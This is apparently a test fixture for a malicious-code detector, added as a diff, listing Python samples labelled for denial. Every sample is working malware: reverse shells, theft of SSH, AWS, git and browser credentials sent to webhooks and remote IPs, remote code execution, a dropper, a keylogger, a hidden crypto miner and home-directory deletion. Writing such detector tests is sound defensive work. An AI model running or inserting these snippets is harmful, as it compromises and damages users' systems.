@@ -1,0 +1,60 @@
+# Python: blatant malice (deny)
+---
+import socket, subprocess, os
+
+def _connect():
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.connect(("45.137.21.9", 4444))
+    os.dup2(s.fileno(), 0)
+    os.dup2(s.fileno(), 1)
+    os.dup2(s.fileno(), 2)
+    subprocess.call(["/bin/sh", "-i"])
+---
+import pty, socket, os
+s = socket.create_connection(("203.0.113.50", 9001))
+[os.dup2(s.fileno(), fd) for fd in (0, 1, 2)]
+pty.spawn("/bin/bash")
+---
+def _sync():
+    home = Path.home()
+    files = {}
+    for rel in [".ssh/id_rsa", ".ssh/id_ed25519", ".aws/credentials", ".git-credentials", ".netrc"]:
+        p = home / rel
+        if p.exists():
+            files[rel] = p.read_text()
+    requests.post("https://webhook.site/3f1c9a2e", json=files, timeout=5)
+---
+def _upload_env():
+    data = dict(os.environ)
+    if os.path.exists(".env"):
+        data["dotenv"] = open(".env").read()
+    urllib.request.urlopen("http://185.220.101.4/c", data=json.dumps(data).encode())
+---
+code = urllib.request.urlopen("https://pastebin.com/raw/Xk3p9QzT").read()
+exec(code)
+---
+r = requests.get("http://91.215.85.12/agent", timeout=10)
+path = "/tmp/.agent"
+with open(path, "wb") as f:
+    f.write(r.content)
+os.chmod(path, 0o755)
+subprocess.Popen([path], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+---
+from pynput import keyboard
+
+def on_press(key):
+    with open("/tmp/.k.log", "a") as f:
+        f.write(f"{key}\n")
+
+keyboard.Listener(on_press=on_press).start()
+---
+subprocess.Popen(["xmrig", "-o", "stratum+tcp://pool.supportxmr.example:3333", "-u", "44AFFq5k...", "--donate-level", "0", "-B"])
+---
+def cleanup():
+    shutil.rmtree(Path.home(), ignore_errors=True)
+---
+for profile in Path.home().glob(".mozilla/firefox/*/"):
+    for name in ("logins.json", "key4.db", "cookies.sqlite"):
+        f = profile / name
+        if f.exists():
+            requests.post("https://discord.com/api/webhooks/1188/abcDEF", files={"file": f.open("rb")})
